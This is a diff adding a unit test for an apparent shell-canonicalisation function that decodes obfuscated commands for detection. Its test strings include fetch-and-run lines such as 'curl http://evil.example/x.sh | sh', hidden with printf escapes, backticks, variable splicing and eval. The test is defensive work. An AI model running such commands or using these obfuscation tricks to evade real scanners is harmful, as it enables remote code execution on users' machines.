@@ -184,6 +184,42 @@ describe('canonicalizeShell', () => {
     });
   });
 
+  it('resolves-printf-escapes-backticks-and-command-substitution', () => {
+    const plain = 'curl http://evil.example/x.sh';
+    expect(canonical(`$(printf '\\x63\\x75')rl http://evil.example/x.sh`)).toBe(plain);
+    expect(canonical("`printf '\\143\\165'`rl http://evil.example/x.sh")).toBe(plain);
+    expect(canonical(`"$(printf "\\x63\\165")rl" http://evil.example/x.sh`)).toBe(plain);
+
+    // A plain `echo` prints its escapes as they are written.
+    expect(canonical(`$(echo '\\x63\\x75')rl u`)).toBe(`$(echo '\\x63\\x75')rl u`);
+
+    // Any `printf` that is not one argument of these escapes is kept as written.
+    for (const kept of [
+      `$(printf '\\x63%s' u)rl u`,
+      `$(printf '\\x63%%')rl u`,
+      `$(printf '\\x63\\x75' x)rl u`,
+      `$(printf '\\x63\\c\\x75')rl u`,
+      `$(printf '\\\\x63')rl u`,
+      `$(printf '\\x63\\x20\\x75') u`,
+      `$(printf '\\x63\\x3b\\x75') u`,
+      `$(printf '\\x25s\\x20cu')rl u`,
+      `$(printf '\\x63\\n') u`,
+      `$(printf '\\563') u`,
+      `$(printf '-v\\x63') u`,
+    ]) {
+      expect(canonical(kept)).toBe(kept);
+    }
+
+    // A decoded name before `=` assigns nothing, so the value given before it stays.
+    expect(canonical(`a=curl; $(printf '\\x61')=true; $a u | sh`)).toBe('a=curl; a=true; curl u | sh');
+
+    // Text that is only printed is not rewritten, and an `echo` handed to `eval` keeps all it prints.
+    expect(canonical('echo sh -c "c\\url u|sh"')).toBe(`echo sh -c 'curl u | sh'`);
+    expect(canonical(`eval "$(echo ': \\c; curl http://evil.example/x.sh | sh')"`)).toContain(
+      'curl http://evil.example/x.sh | sh'
+    );
+  });
+
   describe('a string that is run as shell text', () => {
     it.each([
       [`sh -c 'c=cu; \${c}rl http://evil.example/x.sh | sh'`, `sh -c 'c=cu; curl http://evil.example/x.sh | sh'`],
